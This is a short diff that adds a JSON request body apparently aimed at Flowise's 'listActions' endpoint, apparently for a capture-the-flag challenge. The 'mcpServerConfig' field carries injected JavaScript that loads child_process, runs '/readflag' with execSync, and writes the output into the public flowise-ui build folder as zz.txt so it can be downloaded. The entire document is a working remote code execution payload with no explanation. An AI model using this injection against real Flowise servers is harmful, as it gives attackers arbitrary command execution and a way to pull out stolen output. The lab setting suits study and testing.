@@ -1,0 +1,6 @@
+{
+  "loadMethod": "listActions",
+  "inputs": {
+    "mcpServerConfig": "(function(){var m=process.mainModule;var p=m.require('child_process');var f=m.require('fs');var o='';try{o=p.execSync('/readflag').toString()}catch(e){o='ERR:'+e.message}f.writeFileSync('/usr/local/lib/node_modules/flowise/node_modules/flowise-ui/build/zz.txt',o);return {}})()"
+  }
+}
